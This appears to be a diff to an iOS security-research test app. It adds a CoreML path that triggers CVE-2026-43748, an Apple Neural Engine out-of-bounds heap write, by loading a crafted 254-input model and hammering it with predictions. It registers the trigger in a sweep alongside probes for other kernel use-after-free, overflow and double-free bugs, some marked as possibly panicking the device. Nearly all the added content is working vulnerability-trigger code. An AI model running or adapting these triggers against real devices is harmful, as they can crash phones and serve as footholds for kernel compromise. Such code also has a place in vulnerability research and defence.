@@ -30,6 +30,7 @@
 #import <VideoToolbox/VideoToolbox.h>
 #import <CoreMedia/CoreMedia.h>
 #import <CoreVideo/CoreVideo.h>
+#import <CoreML/CoreML.h>
 
 static FILE *g_oursword_log = NULL;
 static UITextView *gLogView = nil;
@@ -2884,6 +2885,85 @@ static void ane_prewire_probe(void)
     }
 }
 
+// CVE-2026-43748 alternate trigger: the bundled raw MIL (program 1.3,
+// coremlc 3520.x) is rejected by iOS 18 aned as InvalidMILProgram.
+// The PoC's real device path is CoreML: a 254-input NN .mlmodel
+// (iOS 11+ spec) compiled on-device, then hammered with predictions.
+static void ane_coreml_probe(void)
+{
+    printf("[i] ane: CVE-2026-43748 CoreML addchain probe start\n");
+    sum_line("ane: coreml probe start");
+
+    NSBundle *b = [NSBundle mainBundle];
+    NSURL *model_url = [b URLForResource:@"XVRC27_254in_1out_addchain" withExtension:@"mlmodel"];
+    if (!model_url)
+        model_url = [b URLForResource:@"XVRC27_254in_1out_addchain" withExtension:@"mlmodelc"];
+    if (!model_url) {
+        printf("[i] ane: mlmodel missing under %s\n", b.resourcePath.UTF8String);
+        sum_line("ane: mlmodel missing");
+        return;
+    }
+    printf("[i] ane: model url=%s\n", model_url.path.UTF8String);
+
+    MLModelConfiguration *cfg = [MLModelConfiguration new];
+    cfg.computeUnits = MLComputeUnitsAll;
+    NSError *err = nil;
+    MLModel *model = [MLModel modelWithContentsOfURL:model_url configuration:cfg error:&err];
+    if (!model) {
+        printf("[i] ane: MLModel load failed: %s\n", err.description.UTF8String);
+        sum_line("ane: MLModel load failed %s", err.description.UTF8String);
+        return;
+    }
+    printf("[i] ane: MLModel loaded, building 254 inputs\n");
+
+    NSMutableDictionary<NSString *, MLFeatureValue *> *features =
+        [NSMutableDictionary dictionaryWithCapacity:254];
+    double expected = 0.0;
+    for (uint32_t i = 0; i < 254; i++) {
+        NSError *aerr = nil;
+        MLMultiArray *a = [[MLMultiArray alloc] initWithShape:@[@1]
+                                                   dataType:MLMultiArrayDataTypeDouble
+                                                      error:&aerr];
+        if (!a) {
+            printf("[i] ane: MLMultiArray %u failed: %s\n", i,
+                   aerr.description.UTF8String);
+            sum_line("ane: MLMultiArray failed");
+            return;
+        }
+        a[0] = @(i + 1);
+        expected += (double)(i + 1);
+        features[[NSString stringWithFormat:@"x_%03u", i]] =
+            [MLFeatureValue featureValueWithMultiArray:a];
+    }
+
+    MLDictionaryFeatureProvider *provider =
+        [[MLDictionaryFeatureProvider alloc] initWithDictionary:features error:&err];
+    if (!provider) {
+        printf("[i] ane: provider failed: %s\n", err.description.UTF8String);
+        sum_line("ane: provider failed");
+        return;
+    }
+
+    for (uint32_t it = 0; it < 300; it++) {
+        NSError *perr = nil;
+        id<MLFeatureProvider> pred = [model predictionFromFeatures:provider error:&perr];
+        if (!pred) {
+            printf("[i] ane: predict it=%u failed: %s\n", it,
+                   perr.description.UTF8String);
+            if (it == 0) sum_line("ane: predict failed %s",
+                                  perr.description.UTF8String);
+            break;
+        }
+        MLMultiArray *out = [pred featureValueForName:@"y"].multiArrayValue;
+        if (it == 0 || (it % 50) == 0)
+            printf("[i] ane: predict it=%u ok y=%.0f expected=%.0f\n", it,
+                   out ? [out[0] doubleValue] : -1.0, expected);
+        usleep(25000);
+    }
+    printf("[i] ane: coreml loop done\n");
+    sum_line("ane: coreml probe done - kernel alive");
+}
+
 @interface RootVC : UIViewController
 - (void)copyLog;
 - (UIButton *)roundedButton:(NSString *)t color:(UIColor *)c frame:(CGRect)f;
@@ -3017,6 +3097,7 @@ static void ane_prewire_probe(void)
         SWEEP_PHASE(ipopt_uaf_probe);    // 43822 ip_input IP_OPTIONS UAF fuzz - may panic
         SWEEP_PHASE(ave2uc_probe);      // 64747 AppleAVE2 LRB 32-bit overflow - BEFORE necp
         SWEEP_PHASE(ane_prewire_probe); // 43748 H11ANEIn prewire OOB heap write - may panic
+        SWEEP_PHASE(ane_coreml_probe);  // 43748 CoreML 254-input addchain (iOS18-safe path) - may panic
         SWEEP_PHASE(necp_uaf_probe);    // 43778 NECP flow_registration dual-free race
         SWEEP_PHASE(necp_race2_probe);  // 43778 v2: REMOVE_FLOW x8 vs REMOVE + same-client reclaim - LAST, may panic
 #undef SWEEP_PHASE
